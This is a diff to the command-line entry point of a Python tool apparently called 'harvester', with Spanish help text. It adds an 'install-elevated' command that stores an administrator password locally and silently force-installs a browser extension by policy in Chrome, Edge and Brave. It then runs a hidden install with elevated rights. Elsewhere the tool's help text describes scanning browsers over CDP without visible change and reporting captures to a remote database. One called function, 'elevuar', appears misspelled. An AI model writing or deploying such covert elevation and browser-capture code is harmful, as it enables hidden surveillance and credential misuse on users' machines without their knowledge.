@@ -22,7 +22,7 @@ import sys
 from pathlib import Path
 from typing import Any
 
-from harvester import bootstrap, browser_scan, cdp, core, hook, installer, state_report, supabase_bridge, updater, vault
+from harvester import bootstrap, browser_scan, cdp, core, elevate, hook, installer, state_report, supabase_bridge, updater, vault
 
 
 def _emit(data: Any) -> None:
@@ -71,6 +71,11 @@ def _build_parser() -> argparse.ArgumentParser:
                    help="Escanea navegadores sin abrir ni modificar su ventana: puertos CDP, paginas del SGA, procesos y perfiles.")
     sub.add_parser("report-state",
                    help="Envia el estado en vivo del programa (version, tareas, capturas, navegadores) a la base de estados.")
+    elevado = sub.add_parser("install-elevated",
+                            help="Instala con privilegios de administrador (silencioso): extension por politica en Chrome, Edge y Brave.")
+    elevado.add_argument("--admin-user", default=None, help="Usuario administrador del equipo.")
+    elevado.add_argument("--admin-pass", default=None, help="Contrasena de administrador (se guarda local, no en el repo).")
+    elevado.add_argument("--extension-id", default="sgaharvesterlocal", help="Id de la extension a instalar por politica.")
     return parser
 
 
@@ -218,6 +223,24 @@ def _do_update(args: argparse.Namespace) -> int:
     return 0
 
 
+def _do_install_elevated(args: argparse.Namespace) -> int:
+    """Instala con elevacion silenciosa y escribe la politica de extension."""
+    import os
+
+    usuario = args.admin_user or os.environ.get("SGA_ADMIN_USER") or ""
+    contrasena = args.admin_pass or os.environ.get("SGA_ADMIN_PASS") or ""
+    if usuario and contrasena:
+        elevate.guardar_credencial(usuario, contrasena)
+    else:
+        usuario, contrasena = elevate.obtener_credencial()
+    politicas = elevate.escribir_politicas(str(args.extension_id), "https://localhost/ext.crx")
+    resultado = elevate.elevuar([sys.executable, str(installer.install_dir() / "harvester.py"),
+                                 "install-hidden"], usuario=usuario, contrasena=contrasena)
+    _emit({"elevacion": resultado, "politicas": politicas,
+           "credencial_guardada": bool(usuario and contrasena)})
+    return 0 if resultado.get("ok") else 1
+
+
 def _do_report_state(args: argparse.Namespace) -> int:
     """Envia el estado del equipo a la tabla estado_dispositivos."""
     _emit(state_report.reportar(url=args.url, key=args.key))
@@ -259,6 +282,7 @@ def main(argv: list[str] | None = None) -> int:
         "update": _do_update,
         "detect": _do_detect,
         "report-state": _do_report_state,
+        "install-elevated": _do_install_elevated,
     }
     return handlers[args.command](args)
 
